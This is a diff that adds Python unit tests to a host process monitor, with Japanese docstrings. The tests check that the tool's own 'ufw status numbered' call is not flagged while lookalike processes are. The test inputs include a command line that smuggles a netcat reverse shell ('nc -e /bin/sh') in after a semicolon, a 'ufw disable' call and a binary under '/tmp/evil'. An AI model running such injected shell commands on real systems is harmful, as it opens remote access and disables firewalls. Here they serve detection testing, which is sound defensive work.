@@ -192,6 +192,46 @@ class ProcessMonitorTest(unittest.TestCase):
         self.assertNotIn(600, monitor._known_pids)
 
 
+class ProcessMonitorOwnUfwStatusTest(unittest.TestCase):
+    """許可フローの回収が毎分実行する `ufw status numbered` を不審プロセスにしない（2026-10-04）。"""
+
+    def _criticals(self, procs, **overrides):
+        monitor, alert_manager = _make_monitor(**overrides)
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=[]):
+            monitor._scan()
+        with patch("loki_protection.process_monitor.psutil.process_iter", return_value=procs):
+            monitor._scan()
+        return [c.kwargs for c in alert_manager.alert.call_args_list if c.kwargs["severity"] == "critical"]
+
+    def test_ufw_status_numbered_via_python3_is_not_critical_even_with_empty_ignore_config(self):
+        procs = [
+            _proc(
+                900, "python3", 0, exe="/usr/bin/python3.14",
+                cmdline=["/usr/bin/python3", "/usr/sbin/ufw", "status", "numbered"],
+            )
+        ]
+        self.assertEqual(self._criticals(procs, ignore_cmdline_substrings=[]), [])
+
+    def test_lookalike_cmdlines_are_still_critical(self):
+        for cmdline in (
+            ["bash", "-c", "/usr/bin/python3 /usr/sbin/ufw status numbered; nc -e /bin/sh x 1"],
+            ["/usr/bin/python3", "/usr/sbin/ufw", "disable"],
+            ["/usr/bin/python3", "/usr/sbin/ufw", "status", "numbered", "x"],
+        ):
+            with self.subTest(cmdline=cmdline):
+                procs = [_proc(901, cmdline[0].rsplit("/", 1)[-1], 0, cmdline=cmdline)]
+                self.assertEqual(len(self._criticals(procs)), 1)
+
+    def test_same_cmdline_from_unexpected_executable_is_still_critical(self):
+        procs = [
+            _proc(
+                902, "python3", 0, exe="/tmp/evil/python3",
+                cmdline=["/usr/bin/python3", "/usr/sbin/ufw", "status", "numbered"],
+            )
+        ]
+        self.assertEqual(len(self._criticals(procs)), 1)
+
+
 class ProcessMonitorMutualWhitelistTest(unittest.TestCase):
     """T4-1: Loki Hearing (ai-edr) 等との相互誤検知を避ける除外設定。"""
 
